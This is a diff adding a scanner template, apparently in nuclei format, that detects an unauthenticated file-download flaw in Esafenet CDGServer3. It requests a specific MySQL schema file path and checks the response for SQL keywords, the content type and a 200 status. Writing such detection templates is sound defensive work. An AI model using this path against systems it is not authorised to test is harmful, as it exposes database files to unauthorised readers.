@@ -1,0 +1,33 @@
+id: esafenet-mysql-fileread
+name: Esafenet CDG mysql - File Read
+author: DhiyaneshDk
+severity: high
+description: CDGServer3 Unauthorized File Download vulnerability is detected.
+tags:
+- esafenet
+- lfi
+- mysql
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /CDGServer3/SQL/MYSQL/create_SmartSec_mysql.sql
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - varchar
+    - create table
+  - type: word
+    part: header
+    words:
+    - application/x-sql
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
